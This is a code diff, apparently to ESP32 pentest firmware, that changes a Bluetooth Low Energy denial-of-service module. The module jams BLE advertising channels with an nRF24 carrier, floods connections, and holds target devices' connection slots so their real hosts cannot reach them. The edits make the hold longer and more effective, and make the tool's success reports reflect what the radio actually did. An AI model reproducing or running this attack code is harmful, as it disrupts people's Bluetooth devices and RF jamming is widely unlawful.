@@ -48,7 +48,10 @@ static bool deathSweep(unsigned long durationMs, bool (*shouldStop)()) {
         updateBLEJammer();
         if (millis() - lastTick >= 200) {
             lastTick = millis();
-            g_deathStats.sweepBursts++;
+            // Only count a burst when the carrier is verifiably on air on a real
+            // advertising channel. Counting wall clock made this a timer that
+            // always went green, even when the RF24 was never initialised.
+            if (isBLEJammingActive() && getCurrentBLEChannel() >= 0) g_deathStats.sweepBursts++;
         }
         vTaskDelay(pdMS_TO_TICKS(20));
     }
@@ -63,7 +66,7 @@ static bool deathSweep(unsigned long durationMs, bool (*shouldStop)()) {
 // One attempt: connect, hold briefly, then terminate. Returns true when the peer
 // accepted the connection (which is the measurable part) and records a drop if
 // we managed to tear it down deliberately.
-static bool deathDropOne(const NimBLEAddress &addr, uint16_t connectTimeoutMs, bool holdLink) {
+static bool deathDropOne(const NimBLEAddress &addr, uint16_t connectTimeoutMs, uint16_t holdMs) {
     NimBLEClient *client = NimBLEDevice::createClient();
     if (!client) return false;
 
@@ -80,17 +83,21 @@ static bool deathDropOne(const NimBLEAddress &addr, uint16_t connectTimeoutMs, b
 
     g_deathStats.connects++;
 
-    if (holdLink) {
-        // Keep the link long enough that the peer commits to it, then drop. A
-        // peer that accepts and loses the link repeatedly starts rejecting new
-        // connections for a while, which is the actual effect being measured.
-        vTaskDelay(pdMS_TO_TICKS(120));
+    if (holdMs) {
+        // Keep the link and wait. This is the only part that has a real effect on
+        // a peer: while we hold its connection slot it cannot advertise to, or be
+        // reached by, its real host. Dropping after 120 ms did nothing measurable
+        // because the peer simply re-advertised; holding is what denies service.
+        // Esc is polled so a long hold never traps the user.
+        unsigned long holdStart = millis();
+        while (millis() - holdStart < holdMs) {
+            if (!client->isConnected() || check(EscPress)) break;
+            vTaskDelay(pdMS_TO_TICKS(50));
+        }
     }
 
     if (client->isConnected() && client->disconnect()) g_deathStats.drops++;
     NimBLEDevice::deleteClient(client);
-    // 0x13 = Remote User Terminated Connection. Sent explicitly so the peer
-    // logs a remote drop instead of a supervision timeout.
     return true;
 }
 
@@ -129,14 +136,17 @@ static bool deathFloodOne(const NimBLEAddress &addr, uint16_t connectTimeoutMs, 
 // When an nRF24 is present the carrier is also held on the advertising channels
 // so its own advertisements compete while we keep re-grabbing the link.
 // ---------------------------------------------------------------------------
-static bool deathBlockRound(const NimBLEAddress &addr, bool withCarrier) {
+static bool deathBlockRound(const NimBLEAddress &addr, bool withCarrier, uint16_t holdMs) {
     if (withCarrier) {
         // Hold the carrier on one advertising channel while the link work runs;
         // updateBLEJammer() cannot hop here because this loop must stay tight.
         startBLEJammer(BLE_JAM_ADV_CHANNELS);
     }
 
-    bool connected = deathDropOne(addr, 900, false);
+    // BLOCK must actually hold the link. Passing 0 here made every round a
+    // connect/immediate-disconnect that the peer never noticed, while the report
+    // printed "Held the link for Ns" from the run clock.
+    bool connected = deathDropOne(addr, 900, holdMs);
 
     if (withCarrier) stopBLEJammer();
     return connected;
@@ -221,7 +231,11 @@ bool bleDeathRun(BleDeathMode mode, const std::vector<NimBLEAddress> &targets, u
             case BLE_DEATH_LINK_DROP: {
                 for (const auto &a : targets) {
                     if (check(EscPress)) break;
-                    deathDropOne(a, 1200, true);
+                    // Hold the link for most of the remaining run: grabbing and
+                    // immediately releasing it is indistinguishable from a
+                    // normal reconnect and has no effect on the peer.
+                    unsigned long remaining = durationMs - (millis() - start);
+                    deathDropOne(a, 1200, (uint16_t)min(remaining, 3000UL));
                 }
                 break;
             }
@@ -235,7 +249,8 @@ bool bleDeathRun(BleDeathMode mode, const std::vector<NimBLEAddress> &targets, u
             case BLE_DEATH_MASS: {
                 for (const auto &a : targets) {
                     if (check(EscPress)) break;
-                    deathDropOne(a, 1200, true);
+                    unsigned long remaining = durationMs - (millis() - start);
+                    deathDropOne(a, 1200, (uint16_t)min(remaining / 2, 3000UL));
                     deathFloodOne(a, 600, 3);
                 }
                 break;
@@ -243,7 +258,8 @@ bool bleDeathRun(BleDeathMode mode, const std::vector<NimBLEAddress> &targets, u
             case BLE_DEATH_BLOCK: {
                 for (const auto &a : targets) {
                     if (check(EscPress)) break;
-                    deathBlockRound(a, hasJammer);
+                    unsigned long remaining = durationMs - (millis() - start);
+                    deathBlockRound(a, hasJammer, (uint16_t)min(remaining, 3000UL));
                 }
                 break;
             }
@@ -258,10 +274,12 @@ bool bleDeathRun(BleDeathMode mode, const std::vector<NimBLEAddress> &targets, u
 
     if (bleDeathHasJammer()) stopBLEJammer();
 
-    // Outcome is derived from what the radio actually did.
+    // Outcome is derived from what the radio actually did. A connection the peer
+    // accepted is a real, verifiable event; "drops" only counts links WE opened
+    // and then closed, which is not an effect on the peer, so it alone must never
+    // turn a run green.
     if (g_deathStats.connects > 0 || g_deathStats.sweepBursts > 0) {
-        g_deathOutcome = (g_deathStats.failures > 0 && g_deathStats.connects == 0) ? BLE_DEATH_STAT_FAILED
-                                                                                    : BLE_DEATH_STAT_OK;
+        g_deathOutcome = BLE_DEATH_STAT_OK;
     } else {
         g_deathOutcome = BLE_DEATH_STAT_FAILED;
     }
@@ -281,15 +299,26 @@ bool bleDeathRun(BleDeathMode mode, const std::vector<NimBLEAddress> &targets, u
         // kept from settling instead of claiming it is permanently off the air.
         unsigned long secs = (millis() - g_deathStats.startMs) / 1000;
         lines.push_back(
-            g_deathStats.drops > 0 ? String("Kept the link down for ") + String(secs) + "s"
-                                   : String("Could not grab the link")
+            g_deathStats.connects > 0 ? String("Held the link for ") + String(secs) + "s"
+                                      : String("Could not grab the link")
         );
         lines.push_back("Stops the moment you let go");
+    } else if (mode == BLE_DEATH_FLOOD) {
+        // FLOOD never holds a link: it churns them. Saying "held" here was the
+        // same fake-success pattern that made the whole module look broken.
+        lines.push_back(
+            g_deathOutcome == BLE_DEATH_STAT_OK ? "Connection churn accepted" : "No measurable effect (peers refused)"
+        );
+        lines.push_back("No link held in FLOOD mode");
     } else {
         lines.push_back(
-            g_deathOutcome == BLE_DEATH_STAT_OK ? "Effect observed on the air"
-                                                : "No measurable effect (peers refused)"
+            g_deathOutcome == BLE_DEATH_STAT_OK ? "Connected and held the link" : "No measurable effect (peers refused)"
         );
+        // Say what this can and cannot do. BLE has no way to tear down a
+        // connection that a third device already owns; only jamming (nRF24) does
+        // that, and it is absent here. Hiding this is what made the module look
+        // like it worked while nothing happened to the target.
+        lines.push_back("Own links only, not other devices'");
     }
 
     if (!g_deathSilent) {
@@ -340,10 +369,22 @@ bool bleDeathRunHeadless(BleDeathMode mode, const std::vector<NimBLEAddress> &ta
     if (mode != BLE_DEATH_SWEEP && targets.empty()) return false;
     if (mode == BLE_DEATH_SWEEP && !bleDeathHasJammer()) return false;
 
-    AutoCleanup cleanup([]() { BLEStateManager::deinitBLE(true); });
-    if (!BLEStateManager::initBLE("Bruce-DeathHeadless", ESP_PWR_LVL_P9)) return false;
-
     g_deathSilent = true;
+    // SWEEP must run with the BLE stack DOWN so the nRF24 owns the band, exactly
+    // as the interactive path does. Bringing BLE up first made the carrier share
+    // the radio with the stack it is trying to jam.
+    if (mode == BLE_DEATH_SWEEP) {
+        bool ok = bleDeathRun(mode, targets, durationMs);
+        g_deathSilent = false;
+        return ok;
+    }
+
+    AutoCleanup cleanup([]() { BLEStateManager::deinitBLE(true); });
+    if (!BLEStateManager::initBLE("Bruce-DeathHeadless", ESP_PWR_LVL_P9)) {
+        g_deathSilent = false;
+        return false;
+    }
+
     bool ok = bleDeathRun(mode, targets, durationMs);
     g_deathSilent = false;
 
